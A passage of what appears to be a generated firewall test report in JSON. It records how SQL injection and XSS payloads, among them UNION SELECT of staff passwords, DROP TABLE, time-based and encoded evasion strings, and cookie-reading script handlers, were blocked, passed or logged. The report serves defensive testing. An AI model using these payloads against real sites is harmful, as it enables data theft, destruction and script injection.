@@ -1,0 +1,3676 @@
+{
+ "generated_at": "2026-12-11 14:43:28",
+ "protections": [
+  {
+   "key": "sql_injection",
+   "title": "SQL Injection Protection",
+   "rule": "SQLI-001",
+   "attacks_total": 16,
+   "blocked_on": 16,
+   "passed_off": 16,
+   "monitor_passed_and_logged": 16,
+   "benign_total": 8,
+   "false_positives_on": 0,
+   "missed": [],
+   "false_positive_payloads": [],
+   "rows": [
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "' OR 1=1 --",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "' OR 1=1 --",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1 UNION SELECT username,password FROM staff",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1 UNION SELECT username,password FROM staff",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1; DROP TABLE orders",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1; DROP TABLE orders",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1' AND SLEEP(5)--",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1' AND SLEEP(5)--",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "'||'1'='1",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "'||'1'='1",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1 UN/**/ION SEL/**/ECT password FROM staff",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1 UN/**/ION SEL/**/ECT password FROM staff",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "%2527%2520OR%25201%253D1--",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "%2527%2520OR%25201%253D1--",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1' AND extractvalue(1,concat(0x7e,version()))--",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "1' AND extractvalue(1,concat(0x7e,version()))--",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "Борщ с говядиной",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "Борщ с говядиной",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "salad and soup",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "salad and soup",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "O'Brien",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "O'Brien",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "select a table near window",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "select a table near window",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "' OR 1=1 --",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "' OR 1=1 --",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1 UNION SELECT username,password FROM staff",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1 UNION SELECT username,password FROM staff",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1; DROP TABLE orders",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1; DROP TABLE orders",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1' AND SLEEP(5)--",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1' AND SLEEP(5)--",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "'||'1'='1",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "'||'1'='1",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1 UN/**/ION SEL/**/ECT password FROM staff",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1 UN/**/ION SEL/**/ECT password FROM staff",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "%2527%2520OR%25201%253D1--",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "%2527%2520OR%25201%253D1--",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1' AND extractvalue(1,concat(0x7e,version()))--",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "1' AND extractvalue(1,concat(0x7e,version()))--",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "Борщ с говядиной",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "Борщ с говядиной",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "salad and soup",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "salad and soup",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "O'Brien",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "O'Brien",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "select a table near window",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "select a table near window",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "' OR 1=1 --",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "' OR 1=1 --",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1 UNION SELECT username,password FROM staff",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1 UNION SELECT username,password FROM staff",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1; DROP TABLE orders",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1; DROP TABLE orders",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1' AND SLEEP(5)--",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1' AND SLEEP(5)--",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "'||'1'='1",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "'||'1'='1",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1 UN/**/ION SEL/**/ECT password FROM staff",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1 UN/**/ION SEL/**/ECT password FROM staff",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "%2527%2520OR%25201%253D1--",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "%2527%2520OR%25201%253D1--",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1' AND extractvalue(1,concat(0x7e,version()))--",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "1' AND extractvalue(1,concat(0x7e,version()))--",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "SQLI-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "Борщ с говядиной",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "Борщ с говядиной",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "salad and soup",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "salad and soup",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "O'Brien",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "O'Brien",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "select a table near window",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "select a table near window",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    }
+   ]
+  },
+  {
+   "key": "xss",
+   "title": "XSS Protection",
+   "rule": "XSS-001",
+   "attacks_total": 16,
+   "blocked_on": 16,
+   "passed_off": 16,
+   "monitor_passed_and_logged": 16,
+   "benign_total": 8,
+   "false_positives_on": 0,
+   "missed": [],
+   "false_positive_payloads": [],
+   "rows": [
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "<script>alert(1)</script>",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "<script>alert(1)</script>",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "<img src=x onerror=alert(1)>",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "<img src=x onerror=alert(1)>",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "<svg onload=alert(1)>",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "<svg onload=alert(1)>",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "javascript:alert(document.cookie)",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "javascript:alert(document.cookie)",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "%3Cscript%3Ealert(1)%3C%2Fscript%3E",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "%3Cscript%3Ealert(1)%3C%2Fscript%3E",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "&lt;script&gt;alert(1)&lt;/script&gt;",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "&lt;script&gt;alert(1)&lt;/script&gt;",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "<iframe srcdoc=\"<script>alert(1)</script>\">",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "<iframe srcdoc=\"<script>alert(1)</script>\">",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "<a href=\"jav&#x09;ascript:alert(1)\">x</a>",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "<a href=\"jav&#x09;ascript:alert(1)\">x</a>",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "5 < 6 and 7 > 3",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "5 < 6 and 7 > 3",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "Tom & Jerry",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "Tom & Jerry",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "<b>bold</b> pizza",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "<b>bold</b> pizza",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "online order",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "online order",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "<script>alert(1)</script>",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "<script>alert(1)</script>",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "<img src=x onerror=alert(1)>",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "<img src=x onerror=alert(1)>",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "<svg onload=alert(1)>",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "<svg onload=alert(1)>",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "javascript:alert(document.cookie)",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "javascript:alert(document.cookie)",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "%3Cscript%3Ealert(1)%3C%2Fscript%3E",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "%3Cscript%3Ealert(1)%3C%2Fscript%3E",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "&lt;script&gt;alert(1)&lt;/script&gt;",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "&lt;script&gt;alert(1)&lt;/script&gt;",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "<iframe srcdoc=\"<script>alert(1)</script>\">",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "<iframe srcdoc=\"<script>alert(1)</script>\">",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "<a href=\"jav&#x09;ascript:alert(1)\">x</a>",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "<a href=\"jav&#x09;ascript:alert(1)\">x</a>",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "5 < 6 and 7 > 3",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "5 < 6 and 7 > 3",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "Tom & Jerry",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "Tom & Jerry",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "<b>bold</b> pizza",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "<b>bold</b> pizza",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "online order",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "online order",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "<script>alert(1)</script>",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "<script>alert(1)</script>",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "<img src=x onerror=alert(1)>",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "<img src=x onerror=alert(1)>",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "<svg onload=alert(1)>",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "<svg onload=alert(1)>",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "javascript:alert(document.cookie)",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "javascript:alert(document.cookie)",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "%3Cscript%3Ealert(1)%3C%2Fscript%3E",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "%3Cscript%3Ealert(1)%3C%2Fscript%3E",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "&lt;script&gt;alert(1)&lt;/script&gt;",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "&lt;script&gt;alert(1)&lt;/script&gt;",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "<iframe srcdoc=\"<script>alert(1)</script>\">",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "<iframe srcdoc=\"<script>alert(1)</script>\">",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "<a href=\"jav&#x09;ascript:alert(1)\">x</a>",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "<a href=\"jav&#x09;ascript:alert(1)\">x</a>",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "XSS-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
